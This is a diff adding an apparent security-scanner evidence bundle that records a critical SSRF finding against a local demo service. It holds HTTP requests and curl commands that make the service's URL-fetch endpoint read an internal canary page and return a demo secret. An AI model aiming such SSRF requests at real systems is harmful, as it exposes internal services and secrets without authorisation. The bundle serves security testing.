@@ -1,0 +1,41 @@
+# AegisOps evidence bundle
+# Finding: SSRF: URL-fetch endpoint reads internal service (guard fail-open)
+# Severity: critical · Check: ssrf
+# Bundle sha256: 4cc98c500ba75452dac5992a8ea38d96784142bc184f275ca196ca9698631583
+
+GET http://127.0.0.1:8765/fetch?url=http%3A%2F%2F127.0.0.1%3A8765%2Finternal-canary HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 12:00:40 GMT
+Content-Type: text/html
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+AEGISOPS-INTERNAL-CANARY secret=demo-internal
+
+--- reproducible curl ---
+curl -i 'http://127.0.0.1:8765/fetch?url=http%3A%2F%2F127.0.0.1%3A8765%2Finternal-canary'
+
+GET http://127.0.0.1:8765/fetch?url=http%3A%2F%2Flocalhost%3A8765%2Finternal-canary HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 12:00:40 GMT
+Content-Type: text/html
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+AEGISOPS-INTERNAL-CANARY secret=demo-internal
+
+--- reproducible curl ---
+curl -i 'http://127.0.0.1:8765/fetch?url=http%3A%2F%2Flocalhost%3A8765%2Finternal-canary'
+
